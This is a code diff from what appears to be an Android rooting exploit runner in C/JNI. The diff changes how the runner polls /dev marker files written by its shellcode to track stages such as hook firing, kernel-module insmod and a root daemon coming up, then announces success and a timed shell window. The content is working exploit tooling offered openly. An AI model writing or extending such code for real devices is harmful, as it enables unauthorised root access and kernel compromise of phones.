@@ -793,39 +793,31 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     static const struct {
         const char *path;
         const char *msg;
+        const char *phase;
+        int         phase_rank;
         int         rc;
         int         need_fresh; /* accept only if mtime >= trigger time */
     } markers[] = {
-        { "/dev/df",   "libc++: mutex acquired, loading custom module", -1, 0 },
-        { "/dev/dfH",   "hook: fired fresh this run", -1, 0 },
-        { "/dev/dfgE", "stage: grandchild reached execve", -1, 0 },
-        { "/dev/dfWB", "ko: zram writeback closed (minefield mitigation)", -1, 0 },
-        { "/dev/dfr0", "stage: insmod exit 0", -1, 0 },
-        { "/dev/dfr1", "stage: insmod exit NONZERO", -1, 0 },
-        { "/dev/dfPROBE", "stage: daemon accepted a client", -1, 0 },
-        { "/dev/dfws", "stage: client wait-status recorded", -1, 0 },
-        { "/dev/dfr127", "sud: insmod exec FAILED (127)", -1, 0 },
-        { "/dev/dfr200", "sud: insmod killed by signal", -1, 0 },
-        { "/dev/dfm0", "sud daemon serving", -1, 0 },
-        { "/dev/dfU0", "ko: UMH-bare works (root exec proven!)", -1, 0 },
-        { "/dev/dfL0", "sud: load_ko entered", -1, 0 },
-        { "/dev/dfLF", "sud: fork FAILED", -1, 0 },
-        { "/dev/dfLC", "sud: child alive", -1, 0 },
-        { "/dev/dfLE", "sud: child exec-ing insmod", -1, 0 },
-        { "/dev/dfLW", "sud: parent waiting", -1, 0 },
-        { "/dev/dfX0", "stage: sud child alive, attempting exec", -1, 0 },
-        { "/dev/dfBT", "sud: bind TIMEOUT (50s)", -1, 0 },
-        { "/dev/dfLI", "sud: listen FAILED", -1, 0 },
+        /* Check later-stage evidence first: a panic can arrive between two
+         * polls. Keep only markers emitted by this build's shellcode. */
+        { "/dev/dfr0", "stage: insmod exit 0", "native_df_self_loaded", 4, -1, 0 },
+        { "/dev/dfr1", "stage: insmod exit NONZERO", "native_df_self_failed", 6, -1, 0 },
+        { "/dev/dfWB", "ko: zram writeback closed", "native_df_self_writeback", 3, -1, 0 },
+        { "/dev/dfm0", "sud daemon serving", "native_daemon_ready", 5, -1, 0 },
+        { "/dev/dfH", "hook: fired fresh this run", "native_hook_fired", 2, -1, 0 },
+        { "/dev/df", "libc++: mutex acquired", "native_hook_mutex", 1, -1, 0 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
     time_t t0 = time(NULL);
     /* o1s: ko FIRST (dfr0), sud SECOND (dfm0). SUCCESS needs BOTH:
      * ko without daemon = permissive only; daemon without ko = useless. */
-    int saw_dfm0 = 0, saw_dfr0 = 0, saw_dfwb = 0;
+    int saw_dfm0 = 0, saw_dfr0 = 0, saw_dfwb = 0, insmod_failed = 0;
+    int durable_rank = 0;
 
 
-    for (int elapsed = 0; elapsed < 30000; elapsed += 10) {
-        usleep(10000);
+    for (int elapsed = 0; elapsed < 30000;) {
+        /* No initial sleep: HZH4 0.3.6 rebooted after df but before the
+         * first 10 ms poll could prove whether dfH/dfWB/dfr0 appeared. */
         for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
             if (seen[j] || !has_marker(markers[j].path)) continue;
             if (markers[j].need_fresh && !is_fresh(markers[j].path, t0)) {
@@ -835,38 +827,47 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
             }
             seen[j] = 1;
             REPORTLN("%s", markers[j].msg);
-            if (!strcmp(markers[j].path, "/dev/dfm0")) {
-                saw_dfm0 = 1;
-                REPORTLN("@phase native_daemon_ready");
+            /* @phase forces both the full log and the snapshot to durable
+             * storage. Later-stage polls come first, but an older marker
+             * discovered afterwards must never regress the saved phase. */
+            if (markers[j].phase_rank > durable_rank) {
+                durable_rank = markers[j].phase_rank;
+                REPORTLN("@phase %s", markers[j].phase);
             }
-            if (!strcmp(markers[j].path, "/dev/dfr0")) {
-                saw_dfr0 = 1;
-                REPORTLN("@phase native_df_self_loaded");
-            }
+            if (!strcmp(markers[j].path, "/dev/dfm0")) saw_dfm0 = 1;
+            if (!strcmp(markers[j].path, "/dev/dfr0")) saw_dfr0 = 1;
+            if (!strcmp(markers[j].path, "/dev/dfr1")) insmod_failed = 1;
             if (!strcmp(markers[j].path, "/dev/dfWB")) saw_dfwb = 1;
-            if (saw_dfm0 && saw_dfr0) {
-                rc = 0;
-                REPORTLN("***SUCCESS*** (daemon + ko confirmed, wb-closed: %s)",
-                         saw_dfwb ? "YES" : "NO");
-                if (!g_fast_mode) {
-                    int sec;
-                    for (sec = 0; sec < 300 && !g_window_close; sec++) {
-                        if (sec % 150 == 0)
-                            REPORTLN("=== SHELL %ds: shell window open%s ===",
-                                     300 - sec,
-                                     sec ? "" : "");
-                        sleep(1);
-                    }
-                    if (sec < 300 || g_window_close)
-                        REPORTLN("window closed early (load done, %ds)\n", sec);
-                }
-                goto done;
-            }
             if (markers[j].rc >= 0 && strcmp(markers[j].path, "/dev/dfm0")) {
                 rc = markers[j].rc;
                 goto done;
             }
         }
+        if (insmod_failed) {
+            rc = 3;
+            goto done;
+        }
+        if (saw_dfm0 && saw_dfr0) {
+            rc = 0;
+            REPORTLN("***SUCCESS*** (daemon + ko confirmed, wb-closed: %s)",
+                     saw_dfwb ? "YES" : "NO");
+            if (!g_fast_mode) {
+                int sec;
+                for (sec = 0; sec < 300 && !g_window_close; sec++) {
+                    if (sec % 150 == 0)
+                        REPORTLN("=== SHELL %ds: shell window open%s ===",
+                                 300 - sec,
+                                 sec ? "" : "");
+                    sleep(1);
+                }
+                if (sec < 300 || g_window_close)
+                    REPORTLN("window closed early (load done, %ds)\n", sec);
+            }
+            goto done;
+        }
+        int poll_ms = elapsed < 250 ? 1 : 10;
+        usleep(poll_ms * 1000);
+        elapsed += poll_ms;
     }
     REPORTLN("***FAILED***: check logs");
 done:
